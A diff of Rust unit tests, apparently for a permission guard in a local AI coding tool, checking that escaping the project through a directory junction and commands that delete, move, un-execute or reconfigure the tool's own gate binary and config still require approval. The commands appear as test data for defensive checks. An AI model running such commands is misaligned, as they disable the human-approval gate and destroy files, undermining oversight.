         if folds {
@@ -1835,7 +1751,17 @@ mod tests {
         assert_eq!(edit("src\\c.rs".into()), None);
         assert!(edit("C:\\Windows\\win.ini".into()).is_some());
         assert!(edit("..\\x.rs".into()).is_some());
+        // a junction in the project that leads out of it
+        let out = std::env::temp_dir().join(format!("lpj-guard-junction-{}", std::process::id()));
+        std::fs::create_dir_all(&out).unwrap();
+        let made = crate::platform::proc::command("cmd").args(["/c", "mklink", "/J"]).arg(proj.join("way")).arg(&out).output().is_ok_and(|o| o.status.success());
+        if made && crate::platform::fs::canonicalize(&proj.join("way")).is_ok_and(|w| !w.starts_with(&proj)) {
+            assert!(edit("way\\x.txt".into()).is_some());
+            assert!(ask("Remove-Item -Recurse way\\x").is_some());
+        }
+        let _ = std::fs::remove_dir(proj.join("way"));
         let _ = std::fs::remove_dir_all(proj);
+        let _ = std::fs::remove_dir_all(out);
     }
 
     #[test]
@@ -1861,17 +1787,7 @@ mod tests {
             assert_eq!(edit(f, &proj), Some(format!("it changes {f}, in LocalLM's own folder")));
         }
         let ask = |cmd: &str| still_asks("bash", &json!({ "command": cmd }), Some(&proj), None);
-        let lines = if crate::platform::WINDOWS {
-            vec![
-                format!("del \"{gate}.exe\""),
-                format!("move \"{gate}.exe\" \"{gate}.old\""),
-                format!("echo [hooks] >> \"{config}\""),
-                format!("copy x.json \"{mcp}\""),
-                format!("cd /d \"{}\" && del jcode\\gate\\llm-panel-gate.exe", root.display()),
-                format!("powershell -Command \"Remove-Item '{gate}.exe'\""),
-            ]
-        } else {
-            vec![
+        let lines = [
                 format!("rm '{gate}'"),
                 format!("chmod -x '{gate}'"),
                 format!("mv '{gate}' '{gate}.old'"),
@@ -1880,8 +1796,7 @@ mod tests {
                 format!("tool --config='{config}'"),
                 format!("cd '{}' && rm jcode/gate/llm-panel-gate", root.display()),
                 format!("bash -c \"rm '{gate}'\""),
-            ]
-        };
+        ];
         for l in &lines {
             assert!(ask(l).is_some_and(|why| why.contains("LocalLM's own folder")), "{l}: {:?}", ask(l));
         }
